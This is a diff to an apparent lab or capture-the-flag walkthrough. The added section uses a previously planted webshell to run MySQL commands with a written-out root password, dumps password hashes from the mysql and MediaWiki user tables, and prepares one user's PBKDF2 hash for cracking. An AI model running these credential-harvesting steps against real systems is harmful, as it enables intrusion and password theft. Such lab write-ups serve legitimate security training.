@@ -110,3 +110,36 @@ put webshell.php /upload/nydia_webshell.php
 
 ### PHP Web Server
 
+* via the webshell made before, execute some things to poke around in mysql
+
+`mysql -u root -p1Tookie -e "SHOW DATABASES"`
+
+
+<img width="147" height="107" alt="image" src="https://github.com/user-attachments/assets/adb1502e-5cb2-46b2-884b-1024f7241494" />
+
+mysql -u root -p1Tookie --database=mysql -e "SHOW TABLES"
+
+<img width="196" height="395" alt="image" src="https://github.com/user-attachments/assets/79353aaf-8e1c-46d9-88e2-786f06e9b23c" />
+
+* poke around for the password hashes
+
+`mysql -u root -p1Tookie --database=mysql -e "SELECT * FROM mysql.user;"`
+
+<img width="954" height="139" alt="image" src="https://github.com/user-attachments/assets/a511e4dd-5aa2-4eb1-976d-7a4a7cc3f050" />
+
+* this hash matches the password we already have cracked
+
+<img width="813" height="59" alt="image" src="https://github.com/user-attachments/assets/98974708-e8bc-4a7e-a60d-6713ed1b736a" />
+
+* lets zoom over to the mediawiki database instead
+
+`mysql -u root -p1Tookie --database=mediawiki -e "SELECT user_name, user_password FROM mediawiki.user"`
+
+<img width="1056" height="75" alt="image" src="https://github.com/user-attachments/assets/2b6a1151-0f05-4951-88ef-4e7e5acfadcf" />
+
+* put Pippins hash into a file called hashPippin.txt but remove the following parts:
+  * `:64:`
+  * :pbkdf2:
+* what should be left:
+
+`sha512:30000:7zMbdjXKrFDDq4CRF5q9ow==:49ImFWdWRVz2dCDsJPj+P0Xovz153VenjKk7npuK7u5xgo21IUh+eY0QH8fQxdH/Cjx3zxZyQcfNChAnP11GNg==`
